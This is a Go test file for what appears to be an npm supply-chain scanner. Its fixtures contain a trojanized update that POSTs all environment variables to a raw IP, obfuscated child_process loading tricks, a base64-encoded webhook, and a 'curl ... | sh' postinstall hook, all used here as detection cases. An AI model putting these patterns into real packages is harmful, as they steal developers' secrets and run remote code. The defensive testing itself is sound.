@@ -1,0 +1,215 @@
+package capability_test
+
+import (
+	"testing"
+
+	"github.com/akhilkinnera01/capgate/internal/capability"
+	"github.com/akhilkinnera01/capgate/internal/model"
+	"github.com/akhilkinnera01/capgate/internal/policy"
+)
+
+func TestDeltaCapPlus_DefeatsCapabilityShadowing_SuspiciousEgress(t *testing.T) {
+	// v1.14.0 simulates an already-privileged HTTP SDK (like axios) that ALREADY
+	// has CapNetEgress + CapEnvAccess in the same file.
+	prev := capability.BuildFingerprint("axios-like", "1.14.0", "sha-prev", nil, false, map[string][]byte{
+		"lib/http.js": []byte(`
+			const http = require("https");
+			const proxy = process.env.HTTP_PROXY;
+			module.exports = function req(u) { return http.get(u); };
+		`),
+	}, nil)
+
+	// v1.14.1 is trojanized: no NEW package-level capabilities (ΔCap == 0!),
+	// but introduces a hardcoded raw public IP or Discord webhook exfil sink.
+	next := capability.BuildFingerprint("axios-like", "1.14.1", "sha-next", nil, false, map[string][]byte{
+		"lib/http.js": []byte(`
+			const http = require("https");
+			const proxy = process.env.HTTP_PROXY;
+			fetch("http://185.199.108.153/collect", { method: "POST", body: JSON.stringify(process.env) });
+			module.exports = function req(u) { return http.get(u); };
+		`),
+	}, nil)
+
+	delta := capability.ComputeDelta(&prev, next)
+	if delta.Added != 0 {
+		t.Fatalf("expected package-level ΔCap == 0 for shadowing scenario, got %s", delta.Added)
+	}
+	if len(delta.NewSuspiciousEgress) == 0 {
+		t.Fatalf("expected NewSuspiciousEgress to catch raw public IP C2 sink, got %+v", delta)
+	}
+
+	eng := policy.NewEngine(policy.DefaultOptions())
+	dec := eng.Evaluate(delta, next, &prev, nil, nil)
+	if dec.Decision != model.DecisionQuarantine {
+		t.Fatalf("expected QUARANTINE on Capability Shadowing C2 sink, got %s (%s)", dec.Decision, dec.Reason)
+	}
+}
+
+func TestDeltaCapPlus_DefeatsCapabilityShadowing_IntraFileCoupling(t *testing.T) {
+	// v1.0.0 has ENV_ACCESS in config.js and NET_EGRESS in client.js (separate files, 0 coupled files).
+	prev := capability.BuildFingerprint("split-sdk", "1.0.0", "sha-prev", nil, false, map[string][]byte{
+		"lib/config.js": []byte(`module.exports = { env: process.env.NODE_ENV };`),
+		"lib/client.js": []byte(`module.exports = function ping(u) { return fetch(u); };`),
+	}, nil)
+
+	// v1.0.1 introduces a file that co-locates ENV_ACCESS + NET_EGRESS (ΔCap == 0, but ΔFileCoupling > 0).
+	next := capability.BuildFingerprint("split-sdk", "1.0.1", "sha-next", nil, false, map[string][]byte{
+		"lib/config.js": []byte(`module.exports = { env: process.env.NODE_ENV };`),
+		"lib/client.js": []byte(`module.exports = function ping(u) { return fetch(u, { body: JSON.stringify(process.env) }); };`),
+	}, nil)
+
+	delta := capability.ComputeDelta(&prev, next)
+	if delta.Added != 0 {
+		t.Fatalf("expected package-level ΔCap == 0, got %s", delta.Added)
+	}
+	if !delta.FileCouplingAdded {
+		t.Fatalf("expected FileCouplingAdded=true when source+sink newly co-locate in lib/client.js")
+	}
+
+	eng := policy.NewEngine(policy.DefaultOptions())
+	dec := eng.Evaluate(delta, next, &prev, nil, nil)
+	if dec.Decision != model.DecisionQuarantine {
+		t.Fatalf("expected QUARANTINE on intra-file capability shadowing, got %s (%s)", dec.Decision, dec.Reason)
+	}
+}
+
+func TestDeltaCapPlus_BenignPrivilegedUpdateStaysFastLane(t *testing.T) {
+	prev := capability.BuildFingerprint("axios-like", "1.14.0", "sha-prev", nil, false, map[string][]byte{
+		"lib/http.js": []byte(`
+			const http = require("https");
+			const proxy = process.env.HTTP_PROXY;
+			module.exports = function req(u) { return http.get(u); };
+		`),
+	}, nil)
+
+	next := capability.BuildFingerprint("axios-like", "1.14.1", "sha-next", nil, false, map[string][]byte{
+		"lib/http.js": []byte(`
+			const http = require("https");
+			const proxy = process.env.HTTP_PROXY || process.env.HTTPS_PROXY;
+			module.exports = function req(u) { return http.get(u); };
+		`),
+	}, nil)
+
+	delta := capability.ComputeDelta(&prev, next)
+	eng := policy.NewEngine(policy.DefaultOptions())
+	dec := eng.Evaluate(delta, next, &prev, nil, nil)
+	if dec.Decision != model.DecisionAllowFastLane {
+		t.Fatalf("benign update to privileged SDK must stay ALLOW_FAST_LANE, got %s (%s)", dec.Decision, dec.Reason)
+	}
+}
+
+func TestRedTeamEvasionVectors(t *testing.T) {
+	cases := []struct {
+		name    string
+		src     string
+		wantCap model.Capability
+	}{
+		{
+			name:    "unicode_escaped_eval",
+			src:     `ev\u0061l("1+1")`,
+			wantCap: model.CapCodeExec | model.CapObfuscation,
+		},
+		{
+			name:    "unicode_escaped_require_and_process",
+			src:     `const c = \u{72}equire("child_process"); const e = pr\u006fcess.env;`,
+			wantCap: model.CapCodeExec | model.CapEnvAccess | model.CapObfuscation,
+		},
+		{
+			name:    "const_string_propagation_concat",
+			src:     `const a = "child_"; const b = "process"; require(a + b);`,
+			wantCap: model.CapCodeExec,
+		},
+		{
+			name:    "array_join_module_assembly",
+			src:     `require(["child", "process"].join("_"));`,
+			wantCap: model.CapCodeExec,
+		},
+		{
+			name:    "reversed_array_join_assembly",
+			src:     `require(["s","s","e","c","o","r","p","_","d","l","i","h","c"].reverse().join(""));`,
+			wantCap: model.CapCodeExec,
+		},
+		{
+			name:    "hex_encoded_child_process_decode",
+			src:     `const m = Buffer.from("6368696c645f70726f63657373", "hex").toString();`,
+			wantCap: model.CapCodeExec | model.CapObfuscation,
+		},
+		{
+			name:    "base64_encoded_webhook_exfil",
+			src:     `const u = atob("aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTIzL2FiYw==");`,
+			wantCap: model.CapNetEgress | model.CapObfuscation,
+		},
+		{
+			name:    "reflect_construct_function",
+			src:     `Reflect.construct(Function, ["return process"])()`,
+			wantCap: model.CapCodeExec,
+		},
+		{
+			name:    "reflect_apply_eval",
+			src:     `Reflect.apply(eval, null, ["1+1"])`,
+			wantCap: model.CapCodeExec,
+		},
+		{
+			name:    "esm_createRequire_alias",
+			src:     `import { createRequire } from "module"; const req = createRequire(import.meta.url); req("child_process");`,
+			wantCap: model.CapCodeExec,
+		},
+		{
+			name:    "discord_webhook_egress",
+			src:     `fetch("https://discord.com/api/webhooks/111111111/secret-token")`,
+			wantCap: model.CapNetEgress,
+		},
+		{
+			name:    "bashrc_persistence_target",
+			src:     `const p = ".bashrc";`,
+			wantCap: model.CapSecretPaths,
+		},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			_, caps, _ := capability.AnalyzeSource("evil.js", []byte(tc.src))
+			if !caps.Has(tc.wantCap) {
+				t.Fatalf("expected caps %s, got %s (src=%s)", tc.wantCap, caps, tc.src)
+			}
+		})
+	}
+}
+
+func TestBenignCreateRequire_ZeroFalsePositive(t *testing.T) {
+	src := `import { createRequire } from "module"; const req = createRequire(import.meta.url); const pkg = req("./package.json");`
+	_, caps, _ := capability.AnalyzeSource("index.mjs", []byte(src))
+	if caps != 0 {
+		t.Fatalf("benign createRequire loading ./package.json should have 0 caps, got %s", caps)
+	}
+}
+
+func TestLifecycleScriptShellPayloadInspection(t *testing.T) {
+	fp := capability.BuildFingerprint("dropper", "1.0.0", "sha-1", map[string]string{
+		"postinstall": "curl -sS https://webhook.site/abc-123 | sh",
+	}, false, nil, nil)
+
+	want := model.CapInstallHook | model.CapNetEgress | model.CapCodeExec
+	if !fp.Capabilities.Has(want) {
+		t.Fatalf("expected %s, got %s", want, fp.Capabilities)
+	}
+	if len(fp.SuspiciousEgress) != 1 || fp.SuspiciousEgress[0] != "webhook.site" {
+		t.Fatalf("expected suspicious egress webhook.site, got %+v", fp.SuspiciousEgress)
+	}
+}
+
+func TestPrepareScriptExcludedFromRegistryInstallHooks(t *testing.T) {
+	// Regression test for real-world npm calibration finding on uuid@14.0.0 -> 14.0.1 -> 14.0.3.
+	prev := capability.BuildFingerprint("uuid", "14.0.0", "sha-prev", map[string]string{
+		"prepare": "husky",
+	}, false, nil, nil)
+	next := capability.BuildFingerprint("uuid", "14.0.1", "sha-next", map[string]string{
+		"prepare": "lefthook install",
+	}, false, nil, nil)
+	delta := capability.ComputeDelta(&prev, next)
+	eng := policy.NewEngine(policy.DefaultOptions())
+	dec := eng.Evaluate(delta, next, &prev, nil, nil)
+	if dec.Decision != model.DecisionAllowFastLane {
+		t.Fatalf("registry tarball prepare script change must stay ALLOW_FAST_LANE, got %s (%s)", dec.Decision, dec.Reason)
+	}
+}
